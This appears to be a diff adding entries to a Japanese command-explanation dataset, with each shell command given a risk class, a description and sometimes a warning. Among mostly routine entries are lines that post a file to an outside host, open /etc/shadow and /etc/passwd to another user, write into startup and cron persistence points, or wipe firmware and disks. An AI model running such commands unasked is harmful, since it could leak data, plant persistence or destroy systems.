+ipmitool sdr	read	マシンの温度や電圧、ファンの速さなどを表示する	
+ipmitool power status	read	マシンの電源が入っているかを表示する	
+ipmitool sel list	read	マシンの部品が記録した出来事の一覧を表示する	
+ipmitool chassis bootdev pxe	change	マシンの管理用の部品（BMC）につないで、電源や温度などを調べたり、操作したりする（対象は `chassis`、`bootdev`、`pxe`）	
+fwupdmgr get-updates	read	新しくできるファームウェアの一覧を表示する	
+fwupdmgr update -y	change	ファームウェアを、いちばん新しい版にする	caution ファームウェアの書き換えの途中で電源が切れると、マシンが起動しなくなることがあります
+fwupdmgr	read	マシンや機器のファームウェア（部品に入っているソフト）を調べたり、新しくしたりする	
+flashrom -p internal -r a.bin	change	チップの中身を読んで `a.bin` に保存する（チップの読み書きに `internal` を使う）	
+flashrom -p internal -w a.bin	change	チップの中身を `a.bin` で書き換える（チップの読み書きに `internal` を使う）	danger BIOS などの中身を書き換えます。途中で止まったり、中身が合わなかったりすると、マシンが起動しなくなります。先に `-r` で控えを取ってください
+flashrom -p internal -E	change	チップの中身をすべて消す（チップの読み書きに `internal` を使う）	danger BIOS などの中身を書き換えます。途中で止まったり、中身が合わなかったりすると、マシンが起動しなくなります。先に `-r` で控えを取ってください
+flashrom -p internal	read	BIOS などが入っているチップの中身を、読んだり書き換えたりする（チップの読み書きに `internal` を使う）	
+efibootmgr	read	マシンが起動するものの一覧と順番（UEFI の設定）を表示する	
+efibootmgr -v	read	マシンが起動するものの一覧と順番（UEFI の設定）を表示する	
+efibootmgr -o 0001,0002	change	マシンが起動するものの順番を `0001,0002` にする	
+efibootmgr -c -d /dev/sda -p 1 -L Linux -l '\EFI\a.efi'	change	起動するものの一覧に、`Linux` という名前のものを加える	
+efibootmgr -n 2	change	次の 1 回だけ、番号 `2` のものを起動するようにする	
+kexec -l /boot/vmlinuz --initrd=/boot/i --reuse-cmdline	change	`/boot/vmlinuz` を、切り替え先のカーネルとして読み込む	
+kexec -u	change	切り替え先として読み込んであるカーネルを外す	
+mokutil --sb-state	read	セキュアブートが有効かを表示する	
+mokutil --import a.der	change	鍵 `a.der` を、次に起動したときに登録するようにする	
+lsinitramfs /boot/i	read	`/boot/i` に入っているファイルの一覧を表示する	
+dkms status	read	モジュールの一覧と状態を表示する	
+dkms install -m a -v 1	change	モジュール `a` を、カーネルに入れる	
+dkms install a/1	change	モジュール `a/1` を、カーネルに入れる	
+dkms autoinstall	change	今のカーネルに要るモジュールを、まとめて作って入れる	
+kmod list	read	読み込まれているカーネルモジュールの一覧を表示する	
+kmod	read	カーネルモジュール（OS の部品）を調べる	
+nvme list	read	つながっている NVMe のディスクの一覧を表示する	
+nvme smart-log /dev/nvme0	read	`/dev/nvme0` の温度や、使った量、残りの寿命の目安を表示する	
+nvme format /dev/nvme0n1 -s 1	change	`/dev/nvme0n1` の中身をすべて消して、使い始めの状態にする（データを消す）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+nvme sanitize /dev/nvme0 -a 2	change	`/dev/nvme0` の中身を、元に戻せないように、すべて消す（消し方を `2` にする）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+nvme	read	NVMe のディスク（SSD）を調べたり、操作したりする	
+ddrescue /dev/sda a.img a.map	change	`/dev/sda` の中身を、読める所から先に `a.img` にコピーする。どこまで読めたかは `a.map` に記録するので、途中から続けられる	
+ddrescue -f -n /dev/sda /dev/sdb a.map	change	`/dev/sda` の中身を、読める所から先に `/dev/sdb` にコピーする。どこまで読めたかは `a.map` に記録するので、途中から続けられる（コピー先がディスクでも書き込む。読みにくい所を細かく読むのは、あとにする）	danger 書き込む先のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+ddrescue -d -r3 /dev/sda a.img a.map	change	`/dev/sda` の中身を、読める所から先に `a.img` にコピーする。どこまで読めたかは `a.map` に記録するので、途中から続けられる（キャッシュを通さずに、直接読む。読めなかった所を `3` 回まで読み直す）	
+partclone.ext4 -c -s /dev/sda1 -o a.img	change	`/dev/sda1` の、使っている所だけを、`a.img` に保存する	
+partclone.ext4 -r -s a.img -o /dev/sda1	change	`a.img` に保存したものを、`/dev/sda1` に戻す（今の中身は失われる）	danger 書き込む先のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+partclone.ext4 -b -s /dev/sda1 -o /dev/sdb1	change	`/dev/sda1` の、使っている所だけを、`/dev/sdb1` に直接コピーする	danger 書き込む先のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+partclone.restore -s a.img -o /dev/sda1	change	`a.img` に保存したものを、`/dev/sda1` に戻す（今の中身は失われる）	danger 書き込む先のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+partclone.info a.img	read	partclone で保存した `a.img` の中身を調べる	
+testdisk /dev/sda	maybe	`/dev/sda` の、消えたパーティションを探したり、直したりする（画面で選んで操作する）	
+testdisk /list /dev/sda	read	`/dev/sda` のパーティションの一覧を表示する	
+photorec /dev/sda	change	`/dev/sda` から、消えた写真やファイルを探して取り出す（画面で選んで操作する）	
+ntfsfix /dev/sda1	change	`/dev/sda1` の NTFS の、よくある誤りを直す（次に Windows が、詳しく調べるようにする）	
+ntfsfix -n /dev/sda1	read	`/dev/sda1` の NTFS に、よくある誤りがあるかを調べる（直さない）	
+exfatlabel /dev/sda1	read	`/dev/sda1`（exFAT）の名前（ラベル）を表示する	
+exfatlabel /dev/sda1 USB	change	`/dev/sda1`（exFAT）に `USB` という名前（ラベル）を付ける	
+fatlabel /dev/sda1 USB	change	`/dev/sda1`（FAT）に `USB` という名前（ラベル）を付ける	
+make-bcache -B /dev/sda -C /dev/sdb	change	`/dev/sda`、`/dev/sdb` を、bcache（SSD で遅いディスクを速くする仕組み）で使えるようにする（元のディスク（遅いほう）を、この後ろに書く。キャッシュにするディスク（速いほう）を、この後ろに書く）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+bcache show	read	bcache で使っているディスクの一覧を表示する	
+mkfs.ntfs -f /dev/sda1	change	`/dev/sda1` に NTFS のファイルシステムを作る（中のデータは失われる。全体を 0 で埋めずに、すぐに作る）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+mkfs.exfat -n USB /dev/sda1	change	`/dev/sda1` に exFAT のファイルシステムを作る（中のデータは失われる。名前（ラベル）を `USB` にする）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+fsck.exfat /dev/sda1	change	`/dev/sda1` の exFAT のファイルシステムに誤りがないかを調べて、直す	
+fsck.exfat -n /dev/sda1	read	`/dev/sda1` の exFAT のファイルシステムに誤りがないかを調べる（直さない）	
+aa-disable /usr/bin/a	change	`/usr/bin/a` の AppArmor の設定を、使わないようにする	caution AppArmor が止めるはずの操作も、止まらなくなります
+aa-enabled	read	AppArmor が使える状態かを調べる	
+aa-genprof /usr/bin/a	change	`/usr/bin/a` を動かした記録から、AppArmor の設定を作る	
+apparmor_parser -r /etc/apparmor.d/a	change	`/etc/apparmor.d/a` について、もう読み込んである設定も、新しいものに置き換える	
+apparmor_parser -R /etc/apparmor.d/a	change	`/etc/apparmor.d/a` について、読み込んである設定を外す	
+update-ca-certificates	change	信用する認証局の証明書の一覧を作り直す（Debian 系。/usr/local/share/ca-certificates に置いた .crt も加える）	
+update-ca-certificates --fresh	change	信用する認証局の証明書の一覧を作り直す（Debian 系。/usr/local/share/ca-certificates に置いた .crt も加える。一覧をいったん空にして、初めから作り直す）	
+update-ca-trust	change	信用する認証局の証明書の一覧を作り直す（Red Hat 系。/etc/pki/ca-trust/source/anchors に置いたものも加える）	
+update-ca-trust extract	change	信用する認証局の証明書の一覧を作り直す（Red Hat 系）	
+kinit a@B	change	Kerberos に、ユーザー `a@B` としてログインする	
+kinit	change	Kerberos（会社などで、1 回のログインでいくつものサービスを使う仕組み）にログインする	
+klist	read	Kerberos のログインの記録と、期限を表示する	
+kdestroy	change	Kerberos のログインの記録を消す（ログアウトする）	
+netplan try --timeout 30	change	ネットワークの設定を試しに反映して、確かめなければ元に戻す（元に戻すまで `30` 秒待つ）	
+netplan get	read	ネットワークの設定を、まとめて表示する	
+netplan set ethernets.eth0.dhcp4=true	change	ネットワークの設定を `ethernets.eth0.dhcp4=true` にする（まだ反映しない）	
+ipset create a hash:ip	change	アドレスなどの集まり `a` を作る	
+ipset add a 1.2.3.4	change	アドレスなどの集まり `a` に `1.2.3.4` を加える	
+ipset list	read	アドレスなどの集まりの一覧と中身を表示する	
+ipset destroy	change	アドレスなどの集まりを、すべて消す	
+ninja -C build	change	build.ninja に書いた手順で、プログラムを作る（`build` に移ってから始める）	
+ninja -n	read	build.ninja に書いた手順で、何をするかを表示する（実行しない）	
+ninja -t clean	change	ninja で作ったファイルを消す	
+pkg-config --cflags --libs gtk4	read	ライブラリ `gtk4` を使うために、コンパイルとリンクのときに要るオプションを表示する	
+pkg-config --modversion a	read	ライブラリ `a` の版を表示する	
+pkg-config --exists a	read	ライブラリ `a` が入っているかを調べる	
+virtualenv .venv	change	`.venv` に Python の仮想環境（パッケージを分けて入れる場所）を作る	
+pipx install black	change	パッケージ `black` を分けた場所に入れて、コマンドを使えるようにする	
+pipx list	read	pipx で入れたものの一覧を表示する	
+pipx	read	Python で作ったコマンドを、1 つずつ分けた場所に入れる	
+uuidgen	read	重ならない番号（UUID）を作って表示する	
+uuidgen -r	read	重ならない番号（UUID）を作って表示する（乱数で作る）	
+numactl -H	read	CPU とメモリの組（NUMA ノード）の一覧を表示する	
+numactl --cpunodebind=0 --membind=0 ls -l	read	使う CPU とメモリの組（NUMA ノード）を決めて、コマンドを実行する（`0` 番の組の CPU だけで動かす。`0` 番の組のメモリだけを使う）		> 今いるディレクトリの一覧を、権限や大きさなどの詳しい情報付きで表示する
+nvidia-smi	read	NVIDIA の GPU の状態（使用率、メモリ、温度、使っているプロセス）を表示する	
+nvidia-smi -l 1	read	NVIDIA の GPU の状態（使用率、メモリ、温度、使っているプロセス）を表示する（`1` 秒ごとに、くり返し表示する）	
+nvidia-smi --query-gpu=name,memory.used --format=csv	read	NVIDIA の GPU の、`name,memory.used` を表示する	
+nvidia-smi -pl 200	change	NVIDIA の GPU が使う電力を、`200` ワットまでにする	
+nvidia-smi -r -i 0	change	番号が `0` の GPU を動かし直す	
+qemu-img create -f qcow2 a.qcow2 10G	change	大きさが `10G` の、仮想マシンのディスク `a.qcow2` を作る（形式を `qcow2` にする）	
+qemu-img convert -f raw -O qcow2 a b	change	仮想マシンのディスク `a` の形式を変えて、`b` にコピーする（コピー元の形式を `raw` とする。コピー先の形式を `qcow2` にする）	
+qemu-img resize a +5G	change	仮想マシンのディスク `a` を 5G だけ大きくする	
+qemu-img resize --shrink a 5G	change	仮想マシンのディスク `a` の大きさを `5G` にする（小さくする）	danger はみ出したデータは元に戻せません。先に、中のパーティションを小さくしておいてください
+qemu-img info a	read	仮想マシンのディスク `a` の、形式や大きさを表示する	
+qemu-img snapshot -l a	read	仮想マシンのディスク `a` のスナップショットの一覧を表示する	
+qemu-img snapshot -a s a	change	仮想マシンのディスク `a` を、スナップショット `s` の時点に戻す	caution スナップショットを取ったあとの変更は消えます。仮想マシンを止めてから進めてください
+fc-list	read	入っているフォントの一覧を表示する	
+fc-list :lang=ja	read	フォントのうち、`:lang=ja` に合うものの一覧を表示する	
+fc-cache -fv	change	フォントの一覧（すばやく探すための記録）を作り直す（新しく見えるものも作り直す。途中でしていることも表示する）	
+createuser -s a	change	PostgreSQL に、ユーザー `a` を作る（何でもできる管理者にする）	
+createuser	change	PostgreSQL に、ユーザー（ロール）を作る	
+dropuser a	change	PostgreSQL から、ユーザー `a` を消す	
+clamscan -r /home	read	`/home` に、ウイルスが入っていないかを調べる（中のディレクトリもたどる）	
+clamscan -ri --remove /home	change	`/home` に、ウイルスが入っていないかを調べる（中のディレクトリもたどる。見つかったものだけを表示する。見つかったものを消す）	caution 間違ってウイルスとみなしたファイルも消えます。`--move` で別の場所に移すほうが安全です
+mkfs.vfat -n USB /dev/sda1	change	`/dev/sda1` に FAT のファイルシステムを作る（中のデータは消える。ラベルを `USB` にする）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+mkfs.btrfs -n 16k /dev/sda1	change	`/dev/sda1` に Btrfs のファイルシステムを作る（中のデータは消える）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+mkntfs -n /dev/sda1	read	`/dev/sda1` に NTFS のファイルシステムを作る（中のデータは失われる。試すだけで、書き込まない）	
+mkntfs /dev/sda1	change	`/dev/sda1` に NTFS のファイルシステムを作る（中のデータは失われる）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+make-bcache -B /dev/sda	change	`/dev/sda` を、bcache（SSD で遅いディスクを速くする仕組み）で使えるようにする（元のディスク（遅いほう）を、この後ろに書く）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+nvidia-smi --query-gpu=name --format=csv	read	NVIDIA の GPU の、`name` を表示する	
+setfacl -m g:dev:rx /etc	change	`/etc` に、グループ `dev` の権限（読みと実行）を加える	
+setfacl -m u:bob:r-- /etc/shadow	change	`/etc/shadow` に、ユーザー `bob` の権限（読み）を加える	danger `/etc/shadow` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+setfacl -m u:bob:r /etc/hosts	change	`/etc/hosts` に、ユーザー `bob` の権限（読み）を加える	
+setfacl -m u::rwx,g::rx,o::- a	change	`a` に、持ち主の権限（読みと書きと実行）と、持ち主のグループの権限（読みと実行）と、そのほかの人の権限（なし）を設定する	
+setfacl -m d:u:bob:rwx /srv	change	`/srv` に、中に新しく作るファイルに付く、ユーザー `bob` の権限（読みと書きと実行）を加える	
+setfacl -m u:bob:rw /etc/passwd	change	`/etc/passwd` に、ユーザー `bob` の権限（読みと書き）を加える	danger `/etc/passwd` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+setfacl -m m::rx a	change	`a` に、加えた権限の上限（読みと実行）を設定する	
+tune2fs -O ^has_journal,dir_index /dev/sda1	change	`/dev/sda1` のファイルシステムで、機能 `dir_index` を使うようにし、機能 `has_journal` を使わないようにする	caution ジャーナル（書きかけを直すための記録）がなくなるので、急に電源が切れたときに、データが壊れやすくなります
+tune2fs -O extents /dev/sda1	change	`/dev/sda1` のファイルシステムで、機能 `extents` を使うようにする	
+tune2fs -c 0 /dev/sda1	change	`/dev/sda1` のファイルシステムを、マウントした回数をもとに検査しないようにする	
+wget --post-data a=1 http://e.com	change	`http://e.com` に、`a=1` を POST で送って、返事を今いるディレクトリに保存する	
+wget --post-file=a http://e.com	change	`http://e.com` に、`a` の中身を POST で送って、返事を今いるディレクトリに保存する	
+echo "$? $!"	read	`"$? $!"` と表示する（`$?` は、直前のコマンドの終了コード（0 なら成功）、`$!` は、最後に裏で動かしたもののプロセスの番号に置き換わる）	
+echo $'\e[1ma'	read	`$'\e[1ma'` と表示する（`\e[1m` は太くする印）	
+grep $'\x01' a	read	`a` から、`$'\x01'` を含む行を選んで表示する	
+echo -e "\e[1;31ma\e[38;5;3mb"	read	`\e[1;31ma\e[38;5;3mb` と表示する（`\e[1;31m` は太くし、文字を赤にする印、`\e[38;5;3m` は色を変える印）	
+echo "alias a=b" >> ~/.bashrc	change	`alias a=b` と出力する。出力は `~/.bashrc` に書き足す（ここに書いたものは、シェルを開くたびに動く）	
+sudo cp a.service /etc/systemd/system/	change	管理者（root）として、`a.service` を `/etc/systemd/system/` へコピーする（ここに置いたものは、systemd のサービスなどの設定になる）	
+cp a /etc/cron.daily/	change	`a` を `/etc/cron.daily/` へコピーする（ここに置いたものは、毎日動く）	
+echo x | sudo tee -a /etc/crontab	change	`x` と表示する | 管理者（root）として、その文字列を、`/etc/crontab` に書き足しながら、標準出力にもそのまま出す（ここに書いたものは、書いた予定のとおりに動く）	
+echo x 2> /etc/rc.local	change	`x` と表示する。エラーは `/etc/rc.local` に書き込む（ここに書いたものは、マシンが起動するときに動く）	
+ln -s /a "$HOME/.config/autostart/a.desktop"	change	`/a` を指すシンボリックリンクを `"$HOME/.config/autostart/a.desktop"` に作る（ここに置いたものは、デスクトップにログインするたびに動く）	
+tune2fs -c 0 -i 0 /dev/sda1	change	`/dev/sda1` のファイルシステムを、マウントした回数や前の検査からの日数をもとに検査しないようにする	
+echo -e "\e[1;31ma"	read	`\e[1;31ma` と表示する（`\e[1;31m` は太くし、文字を赤にする印）	
+echo -n x > ~/.profile	change	`x` と出力する（改行は付けない）。出力は `~/.profile` に書き込む（元の中身は消える。ここに書いたものは、ログインするたびに動く）	caution `~/.profile` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
+echo x | tee -a /etc/crontab	change	`x` と表示する | その文字列を、`/etc/crontab` に書き足しながら、標準出力にもそのまま出す（ここに書いたものは、書いた予定のとおりに動く）	
+echo x | sudo tee /etc/profile.d/a.sh > /dev/null	change	`x` と表示する | 管理者（root）として、その文字列を、`/etc/profile.d/a.sh` に書き込みながら（元の中身は消える）、標準出力にもそのまま出す（ここに書いたものは、ログインするたびに動く）。出力は捨てる	
+sudo tee /etc/profile.d/a.sh	change	管理者（root）として、標準入力から受け取ったものを、`/etc/profile.d/a.sh` に書き込みながら（元の中身は消える）、標準出力にもそのまま出す（ここに書いたものは、ログインするたびに動く）	
+nano a.txt	maybe	`a.txt` をエディターで開いて編集する	
+nano -l +10 a	maybe	`a` をエディターで開いて編集する（行番号を表示する）	
+nano -B a	maybe	`a` をエディターで開いて編集する（保存するときに、前の中身を、名前の後ろに ~ を付けて残す）	
+nano -z	read	色を付けられる言語の一覧を表示する	
+nano -v /etc/hosts	read	`/etc/hosts` をエディターで開いて編集する（読み取り専用で開く）	
+nano	maybe	ファイルを端末の中のエディターで開いて編集する	
+nano -c a	maybe	`a` をエディターで開いて編集する（今いる行と桁を、いつも表示する）	
+echo -e "\033[31m赤\033[0m"	read	`\033[31m赤\033[0m` と表示する（`\033[31m` は文字を赤にする印、`\033[0m` は元に戻す印）	
+printf '%s\t%s\\n' a b	read	書式 `%s\t%s\n` に、`a`、`b` を当てはめて表示する（`\t` はタブ）	
+printf 'a\\n'	read	`a\n` を表示する	
+printf '\a'	read	`\a` を表示する（`\a` は音を鳴らす印）	
+printf 'a%%\\n'	read	書式 `a%%\n` のとおりに表示する	
+echo -e "a\\nb"	read	`a\nb` と表示する（`\n` は改行）	
+echo -e "\\n"	read	`\n` と表示する	
+echo -e 'a\c'	read	`a\c` と表示する（`\c` はここで表示をやめる印）	
+echo a$$	read	`a$$` と表示する（`$$` は、今のシェルのプロセスの番号に置き換わる）	
+echo "$$ $$"	read	`"$$ $$"` と表示する（`$$` は、今のシェルのプロセスの番号に置き換わる）	
+tput bel	read	端末の音を鳴らす	
+printf '\e[2J'	read	`\e[2J` を表示する（`\e[2J` は画面を消す印）	
+echo -e "${R}a${N}"	read	`"${R}a${N}"` と表示する（$ の部分は、値に置き換わる）	
+while ! nc -z h 80; do sleep 1; done	read	条件のコマンドが失敗する間、繰り返す		> 成功と失敗を逆にして、`h` のポート `80` につながるかを調べる | > `1` 秒待つ
+while true; do ls; done	read	止めるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する
+while :; do ls; sleep 5; done	read	止めるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する | > `5` 秒待つ
+until false; do ls; done	read	止めるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する
+until [ -f a ]; do sleep 1; done	read	`a` が普通のファイルとして存在する状態になるまで、次を繰り返す		> `1` 秒待つ
+while [ $i -lt 10 ]; do i=$((i+1)); done	read	`$i` が `10` より小さい間、次を繰り返す		> 変数 `i` を `i+1` の計算の結果にする
+while read -r l; do echo "$l"; done < a.txt	shell	`a.txt` を 1 行ずつ変数 `l` に入れて、次を繰り返す		> 変数 `l` の値を表示する
+cat a | while IFS=, read -r x y; do echo $x; done	shell	`a` の中身を出力する | その中身を 1 行ずつ読み、`,` で区切って、変数 `x`、`y` に入れて、次を繰り返す		> 変数 `x` の値を表示する
+for i in 1 2 3; do echo $i; done	read	for の行に書いた `1`、`2`、`3` を 1 つずつ変数 `i` に入れて、次を繰り返す		> 変数 `i` の値を表示する
+for i in {1..10}; do echo $i; done	read	`1` から `10` までの数を 1 つずつ変数 `i` に入れて、次を繰り返す		> 変数 `i` の値を表示する
+for f in *.txt; do rm "$f"; done	change	`*.txt` に合うファイルを 1 つずつ変数 `f` に入れて、次を繰り返す	caution 消したファイルはごみ箱に入らず、元に戻せません	> `"$f"` を消す（元に戻せない）
+for ((i=0;i<3;i++)); do echo $i; done	read	`i=0;i<3;i++` の計算に従って、次を繰り返す		> 変数 `i` の値を表示する
+for x; do echo $x; done	read	受け取った引数を 1 つずつ変数 `x` に入れて、次を繰り返す		> 変数 `x` の値を表示する
+for i in $(seq 1 3); do echo $i; done	read	コマンド `seq 1 3` の出力を 1 つずつ変数 `i` に入れて、次を繰り返す		> `1` から `3` までの数を表示する | > 変数 `i` の値を表示する
+for i in "$@"; do echo $i; done	read	受け取った引数（`"$@"`）を 1 つずつ変数 `i` に入れて、次を繰り返す		> 変数 `i` の値を表示する
+for i in; do echo $i; done	read	並べるものがないので、中は 1 回も動かない		> 変数 `i` の値を表示する
+select x in a b; do echo $x; break; done	shell	`a`、`b` を番号付きで並べて選ばせ、選んだものを変数 `x` に入れて、次を繰り返す		> 変数 `x` の値を表示する | > 繰り返しを途中でやめる
+case $1 in start) ls;; stop|end) pwd;; *) exit 1;; esac	shell	1 番目の引数（`$1`）によって、することを分ける		> `start` に合うとき | >> 今いるディレクトリの一覧を表示する | > `stop` か `end` に合うとき | >> 今いるディレクトリの場所を表示する | > `*` に合うとき（ほかのすべて） | >> スクリプトを終える（失敗を表す `1` を返す）
+case $1 in a) ls;& b) pwd;; esac	read	1 番目の引数（`$1`）によって、することを分ける		> `a` に合うとき（終わったら、次の枝の中身も続けて実行する。`;&`） | >> 今いるディレクトリの一覧を表示する | > `b` に合うとき | >> 今いるディレクトリの場所を表示する
+case $1 in a) ls;;& *) pwd;; esac	read	1 番目の引数（`$1`）によって、することを分ける		> `a` に合うとき（終わったら、あとのパターンも続けて調べる。`;;&`） | >> 今いるディレクトリの一覧を表示する | > `*` に合うとき（ほかのすべて） | >> 今いるディレクトリの場所を表示する
+[ -z "$1" ] && exit 1	shell	`"$1"` が空の文字かを調べる | スクリプトを終える（失敗を表す `1` を返す）	
+[ -n "$1" ] || { echo a; exit 2; }	shell	`"$1"` が空の文字ではないかを調べる | 次をまとめて実行する		> `a` と表示する | > スクリプトを終える（失敗を表す `2` を返す）
+test $# -eq 0 && exit	shell	受け取った引数の数（`$#`）が `0` と等しい数かを調べる | スクリプトを終える	
+if [ $# -lt 2 ]; then echo usage; exit 1; fi	shell	条件によって、することを分ける		> 受け取った引数の数（`$#`）が `2` より小さいとき | >> `usage` と表示する | >> スクリプトを終える（失敗を表す `1` を返す）
+if command -v git > /dev/null; then ls; fi	read	条件によって、することを分ける		> 次の条件が成り立つとき | >> コマンド `git` の場所などを、実行はせずに表示する（あるかを調べるのに使う）。出力は捨てる | >> 今いるディレクトリの一覧を表示する
+if ! command -v git; then ls; fi	read	条件によって、することを分ける		> 次の条件が成り立つとき | >> 成功と失敗を逆にして、コマンド `git` の場所などを、実行はせずに表示する（あるかを調べるのに使う） | >> 今いるディレクトリの一覧を表示する
+if [ $? -ne 0 ]; then exit 1; fi	shell	条件によって、することを分ける		> 直前のコマンドの終了コード（`$?`）が `0` と等しくない数であるとき | >> スクリプトを終える（失敗を表す `1` を返す）
+if ls; pwd; then id; fi	read	条件によって、することを分ける		> 次の条件が成り立つとき | >> 今いるディレクトリの一覧を表示する | >> 今いるディレクトリの場所を表示する | >> 自分の、ユーザーとグループの番号と名前を表示する
+if ls | grep a; then id; fi	read	条件によって、することを分ける		> 次の条件が成り立つとき | >> 今いるディレクトリの一覧を表示する | >> ファイルの一覧から、`a` を含む行を選んで表示する | >> 自分の、ユーザーとグループの番号と名前を表示する
+if ls && pwd; then id; fi	read	条件によって、することを分ける		> 次の条件が成り立つとき | >> 今いるディレクトリの一覧を表示する | >> 今いるディレクトリの場所を表示する | >> 自分の、ユーザーとグループの番号と名前を表示する
+if ls || pwd; then id; fi	read	条件によって、することを分ける		> 次の条件が成り立つとき | >> 今いるディレクトリの一覧を表示する | >> 今いるディレクトリの場所を表示する | >> 自分の、ユーザーとグループの番号と名前を表示する
+if [[ $a == *.txt && $b != c ]]; then id; fi	read	条件によって、することを分ける		> `$a` が `*.txt` の形式である、かつ、`$b` が `c` と違う文字であるとき | >> 自分の、ユーザーとグループの番号と名前を表示する
+if [[ ! $a =~ ^[0-9]+$ ]]; then id; fi	read	条件によって、することを分ける		> `$a` が、正規表現 `^[0-9]+$` に合わないとき | >> 自分の、ユーザーとグループの番号と名前を表示する
+if ! [[ $a == b || $c == d ]]; then id; fi	read	条件によって、することを分ける		> 「`$a` が `b` と同じ文字である、または、`$c` が `d` と同じ文字である」が成り立たないとき | >> 自分の、ユーザーとグループの番号と名前を表示する
+if ! { ls; pwd; }; then id; fi	read	条件によって、することを分ける		> 次の条件が成り立つとき | >> 成功と失敗を逆にして、次をまとめて実行する | >>> 今いるディレクトリの一覧を表示する | >>> 今いるディレクトリの場所を表示する | >> 自分の、ユーザーとグループの番号と名前を表示する
+if (( a > 1 && b < 2 )); then id; fi	read	条件によって、することを分ける		> `a > 1 && b < 2` が成り立つとき | >> 自分の、ユーザーとグループの番号と名前を表示する
+if ! (( a )); then id; fi	read	条件によって、することを分ける		> `a` が 0 であるとき | >> 自分の、ユーザーとグループの番号と名前を表示する
+ls || true	read	今いるディレクトリの一覧を表示する | 何もせずに、成功として終わる	
+ls || :	read	今いるディレクトリの一覧を表示する | 何もせずに、成功として終わる	
+ls && echo ok || echo ng	read	今いるディレクトリの一覧を表示する | `ok` と表示する | `ng` と表示する	
+mkdir a || exit	change	ディレクトリ `a` を作る | スクリプトを終える	
+cd a || return 1	shell	`a` に移る | 関数を終えて、呼んだ所に戻る（失敗を表す `1` を返す）	
+set -e	shell	どこかで失敗したら、そこで終わるようにする	
+trap 'rm -f a' EXIT	change	シェルやスクリプトが終わるときに、次のコマンドを実行するようにする	caution 消したファイルはごみ箱に入らず、元に戻せません	> `a` を、確認せずに消す（元に戻せない）
+ls &\nwait	shell	裏で動かす（終わるのを待たずに、先へ進む）: 今いるディレクトリの一覧を表示する | 裏で動いているジョブ（コマンド）が、すべて終わるまで待つ	
+(cd a && ls)	shell	( ) の中を、別のシェルで実行する（中で移った場所や変えた変数は、外に残らない）		> `a` に移る | > 今いるディレクトリの一覧を表示する
+{ ls; pwd; } > a.txt	change	次のコマンドの入出力をまとめて扱う。出力は `a.txt` に書き込む（元の中身は消える）		> 今いるディレクトリの一覧を表示する | > 今いるディレクトリの場所を表示する
+f() { ls; return 1; }\nf	shell	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす		> 今いるディレクトリの一覧を表示する | > 関数を終えて、呼んだ所に戻る（失敗を表す `1` を返す）
+f() { ls; }\nif f; then pwd; fi	read	関数 `f` を作る（名前を打つと、次が動く） | 条件によって、することを分ける		> 今いるディレクトリの一覧を表示する | > 次の条件が成り立つとき | >> 関数 `f` を動かす | >> 今いるディレクトリの場所を表示する
+while f; do break; done	maybe	条件のコマンドが成功する間、繰り返す		> `f` を実行する（このコマンドの説明はまだありません） | > 繰り返しを途中でやめる
+for i in a b; do [ $i = a ] && continue; echo $i; done	shell	for の行に書いた `a`、`b` を 1 つずつ変数 `i` に入れて、次を繰り返す		> `$i` が `a` と同じ文字かを調べる | > 今の回の残りを飛ばして、次の回に進む | > 変数 `i` の値を表示する
+until ! ls; do pwd; done	read	条件のコマンドが失敗するまで、繰り返す		> 成功と失敗を逆にして、今いるディレクトリの一覧を表示する | > 今いるディレクトリの場所を表示する
+while ls; pwd; do id; done	read	条件のコマンドが成功する間、繰り返す		> 今いるディレクトリの一覧を表示する | > 今いるディレクトリの場所を表示する | > 自分の、ユーザーとグループの番号と名前を表示する
+exit 0	shell	スクリプトを終える（0 は成功を表す）	
+exit $?	shell	スクリプトを終える（結果として `$?` を返す）	
+exit	shell	スクリプトを終える	
+return 3	shell	関数を終えて、呼んだ所に戻る（失敗を表す `3` を返す）	
+if true; then ls; else pwd; fi	read	条件によって、することを分ける		> 次の条件が成り立つとき | >> 何もせずに、成功として終わる | >> 今いるディレクトリの一覧を表示する | > どれでもないとき | >> 今いるディレクトリの場所を表示する
+if false; then ls; fi	read	条件によって、することを分ける		> 次の条件が成り立つとき | >> 何もせずに、失敗として終わる | >> 今いるディレクトリの一覧を表示する
+time ls	read	かかった時間を計りながら、今いるディレクトリの一覧を表示する	
+! ls	read	成功と失敗を逆にして、今いるディレクトリの一覧を表示する	
+while read -r a b; do echo $a; done <<< "x y"	shell	文字列 `"x y"` を 1 行ずつ変数 `a`、`b` に入れて、次を繰り返す		> 変数 `a` の値を表示する
+while IFS= read -r -d '' f; do echo $f; done < <(find . -print0)	shell	コマンド `find . -print0` の出力を 1 つずつ（ヌル文字で区切って）変数 `f` に入れて、次を繰り返す		> `.` の中から、すべてのものを探して、名前を、空白が入っていても区切りを間違えないように、ヌル文字（名前には使えない文字）で区切って表示する | > 変数 `f` の値を表示する
+ls; exit 1; pwd	shell	今いるディレクトリの一覧を表示する | スクリプトを終える（失敗を表す `1` を返す） | 今いるディレクトリの場所を表示する	
